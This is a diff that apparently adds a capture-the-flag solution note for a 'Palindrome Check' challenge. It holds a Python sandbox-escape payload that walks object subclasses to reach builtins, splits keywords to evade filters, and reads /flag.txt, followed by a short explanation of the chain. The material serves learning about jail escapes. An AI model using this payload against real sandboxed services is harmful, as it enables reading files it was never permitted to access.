@@ -1,0 +1,22 @@
+select "Palindrome Check"
+
+print(
+    next(
+        c.__init__.__globals__['__built' + 'ins__']['op' + 'en']('/flag.txt').__getattribute__('re' + 'ad')()
+            for c in ().__class__.__base__.__subclasses__()
+                if hasattr(c, '__init__') 
+                    and hasattr(c.__init__, '__globals__') 
+                    and '__built' + 'ins__' in c.__init__.__globals__
+    )
+)
+
+1) 
+    () for empty object; 
+    .__class__ get back to the class tuple; 
+    .__base__ get back to the class object
+    .__subclasses__ returns all the classes that Python interpreter has in memory,
+       all the classes which the father is the class object
+
+    The goal is to search if inside the object there is the module builtins which
+    allow us to access the content of the function that are blocked and the we access 
+    to the functions open and read via builtins
